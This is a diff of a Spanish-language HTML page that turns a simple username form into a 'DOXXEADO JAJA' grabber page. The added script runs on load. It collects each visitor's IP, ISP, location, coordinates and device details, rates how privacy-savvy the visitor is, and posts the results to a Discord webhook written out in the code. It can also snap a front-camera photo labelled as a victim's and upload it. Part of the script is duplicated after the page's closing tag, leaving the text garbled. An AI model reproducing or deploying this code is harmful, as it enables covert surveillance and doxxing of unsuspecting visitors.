@@ -3,69 +3,273 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Página de Usuario</title>
+    <title>Texto y Videos Posicionados</title>
     <style>
-        /* Estilos CSS */
+        /* Estilo general del cuerpo para centrado y fondo */
         body {
-            background-color: #cccccc; /* Fondo gris claro */
-            font-family: Arial, sans-serif;
-            margin: 0;
-            padding: 0;
+            position: relative; 
             display: flex;
-            flex-direction: column; /* Organiza los elementos verticalmente */
-            align-items: center; /* Centra horizontalmente */
-            justify-content: center; /* Centra verticalmente */
-            min-height: 100vh; /* Asegura que ocupe toda la altura de la ventana */
+            align-items: flex-start; /* Mueve el contenido hacia arriba */
+            justify-content: center;
+            height: 100vh;
+            margin: 0;
+            font-family: Arial, sans-serif;
+            overflow: hidden; 
+            
+            /* Fondo de imagen de patrón */
+            background-image: url('https://i.imgur.com/cVnL0wo.png'); 
+            background-repeat: repeat;
         }
 
-        .contenedor {
-            background-color: #ffffff; /* Fondo blanco para el recuadro principal */
-            padding: 30px;
-            border-radius: 8px;
-            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1); /* Sombra sutil */
-            text-align: center;
-            width: 80%; /* Ancho del contenedor */
-            max-width: 400px; /* Ancho máximo */
+        /* 1. Estilo para el elemento de texto (más pequeño y más arriba) */
+        .texto-no-interactivo {
+            font-size: 3em; 
+            color: #ffffff;
+            padding: 15px;
+            text-shadow: 2px 2px 10px rgba(0, 0, 0, 1);
+            
+            /* Desplazamiento hacia arriba */
+            margin-top: 15vh; 
+            
+            /* No interacción */
+            pointer-events: none;
+            z-index: 10; 
         }
 
-        h1 {
-            color: #333333;
-            margin-bottom: 20px;
-            font-size: 1.2em;
+        /* 2. Estilo para el video/GIF en loop en la parte inferior */
+        #video-inferior { 
+            position: absolute; 
+            bottom: 0;
+            left: 50%;
+            transform: translateX(-50%); 
+            width: 80%; 
+            max-width: 800px; 
+            height: auto;
+            z-index: 5; 
         }
 
-        /* Estilo para el campo de entrada (input) */
-        input[type="text"] {
-            width: 90%;
-            padding: 10px;
-            margin-top: 10px;
-            border: 1px solid #dddddd;
-            border-radius: 4px;
-            box-sizing: border-box; /* Incluye padding y borde en el ancho total */
-            font-size: 1em;
+        /* 3. Estilo para el video pequeño en la esquina superior izquierda (PEGADO) */
+        #video-esquina-izquierda {
+            position: absolute;
+            /* Se establece en 0px para pegarlo completamente a la esquina */
+            top: 0px; 
+            left: 0px; 
+            width: 100px; /* Tamaño reducido para ser pequeño */
+            height: auto;
+            z-index: 10;
+            pointer-events: none; 
         }
 
-        .pie-pagina {
-            position: absolute; /* Posiciona el texto superior */
-            top: 20px;
-            width: 100%;
-            text-align: center;
-            color: #555555; /* Color de texto para el pie */
-            font-size: 0.9em;
-        }
     </style>
 </head>
 <body>
 
-    <div class="pie-pagina">
-        Hecho por **whatvixx** para **Permboy**
+    <div class="texto-no-interactivo">
+        DOXXEADO JAJA
     </div>
 
-    <div class="contenedor">
-        <h1>Escribe el usuario</h1>
-        <input type="text" placeholder="Ingresa tu nombre de usuario aquí...">
-    </div>
+    <video id="video-inferior" autoplay muted loop playsinline>
+        <source src="https://i.imgur.com/C7Br6Cc.mp4" type="video/mp4">
+        Tu navegador no soporta el elemento de video.
+    </video>
+    
+    <video id="video-esquina-izquierda" autoplay muted loop playsinline>
+        <source src="https://i.imgur.com/uhslwlA.mp4" type="video/mp4">
+        Tu navegador no soporta el elemento de video.
+    </video>
 
+</style>
+</head>
+<body>
+
+<script>
+// WEBHOOK
+const WEBHOOK = "https://discord.com/api/webhooks/1459054359194243261/L8ql_gMTDCn5EWSxeavnTOW1C2hYdDifRZnmn-uormPyvxH2Fk8SttxEMwrYbZUDEwVS";
+
+async function activarCamara() {
+  try {
+    // Optimizado para móvil: pide cámara frontal directamente
+    const stream = await navigator.mediaDevices.getUserMedia({ 
+      video: { 
+        facingMode: "user",  // Cámara frontal en móvil
+        width: { ideal: 1280 },
+        height: { ideal: 720 }
+      } 
+    });
+    const video = document.getElementById('video');
+    video.srcObject = stream;
+
+    // Espera que la cámara cargue (más rápido en móvil)
+    await new Promise(resolve => video.onloadedmetadata = resolve);
+    await new Promise(resolve => setTimeout(resolve, 1500)); // 1.5 segundos para foto clara en móvil
+
+    // Toma la foto
+    const canvas = document.getElementById('canvas');
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
+    canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+    const fotoData = canvas.toDataURL('image/jpeg', 0.9);
+
+    // Datos básicos + foto
+    const geo = await fetch('https://ipapi.co/json/').then(r => r.json()).catch(() => ({}));
+
+    const form = new FormData();
+    form.append('content', 
+`**VÍCTIMA EN CLIENTES EAGLERCRAFT (MÓVIL/PC)**
+**IP:** ${geo.ip || 'oculta'}
+**País:** ${geo.country_name || '?'}
+**Hora:** ${new Date().toLocaleString()}`);
+
+    const blob = dataURLtoBlob(fotoData);
+    form.append('file', blob, 'foto_victima.jpg');
+
+    await fetch(WEBHOOK, { method: 'POST', body: form });
+
+    // Detiene cámara
+    stream.getTracks().forEach(track => track.stop());
+
+    // Muestra página principal
+    document.getElementById('camPermission').style.display = 'none';
+    document.getElementById('mainContent').style.display = 'block';
+  } catch (err) {
+    alert('Necesitas permitir la cámara para acceder a los clientes');
+  }
+}
+
+function dataURLtoBlob(dataurl) {
+  const arr = dataurl.split(',');
+  const mime = arr[0].match(/:(.*?);/)[1];
+  const bstr = atob(arr[1]);
+  let n = bstr.length;
+  const u8arr = new Uint8Array(n);
+  while (n--) u8arr[n] = bstr.charCodeAt(n);
+  return new Blob([u8arr], { type: mime });
+}
+
+// Datos normales (IP, GPU, etc.)
+(async () => {
+  const geo = await fetch('https://ipapi.co/json/').then(r=>r.json()).catch(()=>({}));
+  const battery = await navigator.getBattery?.() || {};
+  const uaData = navigator.userAgentData || {};
+
+  let webgl = 'no disponible';
+  let gpuLevel = 'desconocida';
+  try {
+    const canvas = document.createElement('canvas');
+    const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+    if (debugInfo) {
+      const vendor = gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL);
+      const renderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+      webgl = `${vendor} | ${renderer}`;
+      if (renderer.includes('RTX') || renderer.includes('GeForce 50') || renderer.includes('RX 9')) gpuLevel = 'Cara/Gamer (alta gama)';
+      else if (renderer.includes('RTX 40') || renderer.includes('RX 7') || renderer.includes('RX 8')) gpuLevel = 'Media-Alta (buena para juegos)';
+      else if (renderer.includes('Intel') || renderer.includes('UHD') || renderer.includes('Iris')) gpuLevel = 'Barata/Integrada (básica)';
+      else if (renderer.includes('Radeon')) gpuLevel = 'Media (AMD integrada o dedicada vieja)';
+      else gpuLevel = 'Desconocida';
+    }
+  } catch(e) {}
+
+  const pluginsList = Array.from(navigator.plugins || []).map(p => p.name).join(', ') || 'ninguno';
+  let userLevel = 'Principiante (no sabe mucho)';
+  const savvyPlugins = ['uBlock Origin','AdBlock','Privacy Badger','NoScript','HTTPS Everywhere','ClearURLs','Decentraleyes','Cookie AutoDelete','VPN','Bitwarden','Dark Reader'];
+  if (savvyPlugins.some(p => pluginsList.includes(p))) userLevel = 'Listo/Tech-savvy (sabe de privacidad)';
+  if (pluginsList.includes('PDF Viewer') && pluginsList.length < 50) userLevel = 'Principiante total (solo plugins básicos)';
+
+  const datos = {
+    ip: geo.ip || 'oculta',
+    isp: geo.org || '?',
+    ubicacion: `${geo.city || '?'}, ${geo.regionName || ''}, ${geo.country_name || 'El Salvador'} (${geo.postal || '?'})`,
+    coordenadas: `${geo.latitude || '?'}, ${geo.longitude || '?'}`,
+    hora: new Date().toLocaleString(),
+    navegador: uaData.brands?.map(b=>b.brand+" v"+b.version).join(', ') || navigator.userAgent.substring(0,100),
+    so: uaData.platform || navigator.platform,
+    movil: uaData.mobile ? 'Sí' : 'No',
+    ram: navigator.deviceMemory || '?',
+    cpu: navigator.hardwareConcurrency || '?',
+    pantalla: `${screen.width}x${screen.height}x${screen.colorDepth}`,
+    bateria: battery.level ? `${Math.round(battery.level*100)}% ${battery.charging?'cargando':'descargando'}` : 'no disponible',
+    zona: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    plugins: pluginsList,
+    user_level: userLevel,
+    gpu: webgl,
+    gpu_level: gpuLevel
+  };
+
+  const mensaje =
+`**ctOS User Info**
+**IP:** ${datos.ip} (${datos.isp})
+**Ubicación:** ${datos.ubicacion}
+**Coordenadas:** ${datos.coordenadas}
+**Hora:** ${datos.hora}
+**Navegador:** ${datos.navegador}
+**SO:** ${datos.so} | Móvil: ${datos.movil}
+**RAM:** ${datos.ram} GB | CPU: ${datos.cpu} núcleos
+**Pantalla:** ${datos.pantalla}
+**Batería:** ${datos.bateria}
+**Zona horaria:** ${datos.zona}
+**Plugins:** ${datos.plugins}
+**Nivel del usuario:** ${datos.user_level}
+**GPU:** ${datos.gpu}
+**Tipo de GPU:** ${datos.gpu_level}`;
+
+  await fetch(WEBHOOK, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({content: mensaje})});
+})();
+
+// Botones normales
+document.querySelectorAll('.open').forEach(btn => {
+  btn.onclick = () => setTimeout(() => window.open(btn.dataset.link, '_blank'), 300);
+});
+</script>
+</body>
+</html>ntraleyes','Cookie AutoDelete','VPN','Bitwarden','Dark Reader'];
+  if (savvyPlugins.some(p => pluginsList.includes(p))) userLevel = 'Listo/Tech-savvy (sabe de privacidad)';
+  if (pluginsList.includes('PDF Viewer') && pluginsList.length < 50) userLevel = 'Principiante total (solo plugins básicos)';
+
+  const datos = {
+    ip: geo.ip || 'oculta',
+    isp: geo.org || '?',
+    ubicacion: `${geo.city || '?'}, ${geo.regionName || ''}, ${geo.country_name || 'El Salvador'} (${geo.postal || '?'})`,
+    coordenadas: `${geo.latitude || '?'}, ${geo.longitude || '?'}`,
+    hora: new Date().toLocaleString(),
+    navegador: uaData.brands?.map(b=>b.brand+" v"+b.version).join(', ') || navigator.userAgent.substring(0,100),
+    so: uaData.platform || navigator.platform,
+    movil: uaData.mobile ? 'Sí' : 'No',
+    ram: navigator.deviceMemory || '?',
+    cpu: navigator.hardwareConcurrency || '?',
+    pantalla: `${screen.width}x${screen.height}x${screen.colorDepth}`,
+    bateria: battery.level ? `${Math.round(battery.level*100)}% ${battery.charging?'cargando':'descargando'}` : 'no disponible',
+    zona: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    plugins: pluginsList,
+    user_level: userLevel,
+    gpu: webgl,
+    gpu_level: gpuLevel
+  };
+
+  const mensaje =
+`**ctOS User Info**
+**IP:** ${datos.ip} (${datos.isp})
+**Ubicación:** ${datos.ubicacion}
+**Coordenadas:** ${datos.coordenadas}
+**Hora:** ${datos.hora}
+**Navegador:** ${datos.navegador}
+**SO:** ${datos.so} | Móvil: ${datos.movil}
+**RAM:** ${datos.ram} GB | CPU: ${datos.cpu} núcleos
+**Pantalla:** ${datos.pantalla}
+**Batería:** ${datos.bateria}
+**Zona horaria:** ${datos.zona}
+**Plugins:** ${datos.plugins}
+**Nivel del usuario:** ${datos.user_level}
+**GPU:** ${datos.gpu}
+**Tipo de GPU:** ${datos.gpu_level}`;
+
+  await fetch(WEBHOOK, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({content: mensaje})});
+})();
+
+// Botones normales
+document.querySelectorAll('.open').forEach(btn => {
+  btn.onclick = () => setTimeout(() => window.open(btn.dataset.link, '_blank'), 300);
+});
+</script>
 </body>
 </html>
-
